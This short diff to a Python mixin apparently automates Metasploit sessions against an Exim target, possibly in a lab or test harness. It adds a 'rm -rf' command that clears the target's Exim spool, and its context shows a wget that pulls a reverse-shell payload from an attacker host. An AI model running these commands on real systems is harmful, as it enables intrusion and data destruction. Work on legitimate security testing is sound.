@@ -171,6 +171,12 @@ class MsfModuleMixin:
         payload_file = ''.join(random.choices(string.ascii_lowercase, k=10))
         payload_path = '/tmp/' + payload_file
 
+        # Flush frozen messages from previous attempts so the queue doesn't clog.
+        self.run_shell_command(
+            session_id,
+            'rm -rf /var/spool/exim-cve/input/* /var/spool/exim-cve/msglog/* 2>/dev/null; echo FLUSH_OK',
+        )
+
         dl = self.run_shell_command(
             session_id,
             'wget -q http://{lhost}:8000/linux_x64_reverse_shell_{port}.elf '
@@ -225,6 +231,7 @@ class MsfModuleMixin:
         # is installed, not because of any misconfiguration. The module is x86-only,
         # so it takes an x86 meterpreter payload, and it predates the
         # AutoCheck/ForceExploit mixin, so SESSION is the only option it accepts.
+
         sessions_before = set(self.get_sessions().keys())
 
         self.run_module(
